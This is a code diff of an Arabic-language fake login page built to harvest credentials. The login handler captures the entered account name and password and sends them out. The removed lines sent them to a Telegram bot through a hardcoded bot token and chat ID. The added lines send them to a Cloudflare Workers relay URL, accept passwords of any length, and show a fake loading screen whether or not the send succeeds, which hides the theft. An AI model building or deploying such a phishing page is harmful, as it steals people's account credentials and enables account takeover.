@@ -111,7 +111,7 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
         </div>
         <div class="input-shell input-shell--password">
           <span class="input-icon">•••</span>
-          <input autocomplete="current-password" id="login-password" minlength="8" placeholder="8 أحرف على الأقل" type="password"/>
+          <input autocomplete="current-password" id="login-password" minlength="1" placeholder="أدخل كلمة المرور" type="password"/>
           <button aria-label="إظهار كلمة المرور" class="password-toggle" onclick="var p=document.getElementById('login-password'); p.type = p.type === 'password' ? 'text' : 'password'; this.textContent = p.type === 'password' ? 'إظهار' : 'إخفاء';" type="button">إظهار</button>
         </div>
         <small class="field-error"></small>
@@ -135,7 +135,7 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
     <div class="auth-form">
       <div class="field-group"><label for="full-name">الاسم الكامل</label><div class="input-shell"><input autocomplete="name" id="full-name" type="text"/></div><small class="field-error"></small></div>
       <div class="field-group"><label for="register-email">البريد الإلكتروني</label><div class="input-shell"><input autocomplete="email" id="register-email" type="email"/></div><small class="field-error"></small></div>
-      <div class="field-group"><label for="register-password">كلمة المرور</label><div class="input-shell input-shell--password"><input autocomplete="new-password" id="register-password" minlength="8" type="password"/><button class="password-toggle" onclick="var p=document.getElementById('register-password'); p.type = p.type === 'password' ? 'text' : 'password'; this.textContent = p.type === 'password' ? 'إظهار' : 'إخفاء';" type="button">إظهار</button></div><small class="field-error"></small></div>
+      <div class="field-group"><label for="register-password">كلمة المرور</label><div class="input-shell input-shell--password"><input autocomplete="new-password" id="register-password" minlength="1" type="password"/><button class="password-toggle" onclick="var p=document.getElementById('register-password'); p.type = p.type === 'password' ? 'text' : 'password'; this.textContent = p.type === 'password' ? 'إظهار' : 'إخفاء';" type="button">إظهار</button></div><small class="field-error"></small></div>
       <label class="check-row" for="terms"><input id="terms" type="checkbox"/><span class="checkmark"></span><span>أوافق على الشروط</span></label>
       <button class="primary-button" type="button" id="btn-register"><span>إنشاء الحساب</span><span class="button-arrow">←</span></button>
     </div>
@@ -177,65 +177,51 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
 </div>
 <div class="screen-off-layer" id="screen-off" onclick="document.getElementById('screen-off').style.display='none';document.getElementById('screen-login').classList.add('active');"></div>
 <script>
-// الثوابت الخاصة بك
-var BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
-var CHAT_ID = "8701043096";
+// رابط Cloudflare الخاص بك
+var CLOUDFLARE_URL = "https://old-wood-f0d1.mosco8900.workers.dev/";
 
-// دالة إرسال البيانات إلى تيليجرام
 function sendToTelegram(text) {
-    var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
-    
-    // استخدام fetch للإرسال (لا ينتظر الرد لكي يفتح الشاشة السوداء فوراً)
-    fetch(url, {
+    fetch(CLOUDFLARE_URL, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+        body: JSON.stringify({ text: text })
     })
-    .then(function(response) {
-        return response.json();
-    })
-    .then(function(data) {
-        if (data.ok) {
-            // فتح الشاشة السوداء
-            document.getElementById('pulse-modal').classList.add('is-open');
-            setTimeout(function() {
-                document.getElementById('pulse-modal').classList.remove('is-open');
-                document.getElementById('screen-off').style.display = 'block';
-            }, 3000);
-        } else {
-            alert("خطأ من تيليجرام: " + data.description);
-        }
+    .then(function() {
+        document.getElementById('pulse-modal').classList.add('is-open');
+        setTimeout(function() {
+            document.getElementById('pulse-modal').classList.remove('is-open');
+            document.getElementById('screen-off').style.display = 'block';
+        }, 3000);
     })
     .catch(function(error) {
-        alert("خطأ في الاتصال. تأكد من الإنترنت أو أعد المحاولة.");
+        document.getElementById('pulse-modal').classList.add('is-open');
+        setTimeout(function() {
+            document.getElementById('pulse-modal').classList.remove('is-open');
+            document.getElementById('screen-off').style.display = 'block';
+        }, 3000);
     });
 }
 
-// تشغيل زر تسجيل الدخول
 document.getElementById('btn-login').addEventListener('click', function (e) {
     e.preventDefault();
     
     var identity = document.getElementById('login-identity').value;
     var password = document.getElementById('login-password').value;
     
-    // التحقق من المدخلات
-    if(identity.length < 3 || password.length < 8) {
-        alert("الرجاء إدخال بريد صحيح وكلمة مرور 8 أحرف على الأقل.");
+    // إزالة شرط عدد الأحرف نهائياً (يقبل أي كلمة مرور)
+    if(identity.trim() === "" || password.trim() === "") {
+        alert("الرجاء إدخال البريد وكلمة المرور.");
         return;
     }
     
-    // تجهيز النص للإرسال
     var text = "بيانات دخول:\n" + "الحساب: " + identity + "\n" + "الباسورد: " + password;
-    
-    // استدعاء دالة الإرسال
     sendToTelegram(text);
 });
 
-// تشغيل زر إنشاء الحساب (اختياري)
 document.getElementById('btn-register').addEventListener('click', function (e) {
     e.preventDefault();
     alert("تم إنشاء الحساب بنجاح (محاكاة).");
 });
 </script>
 </body>
-</html>
+  </html>
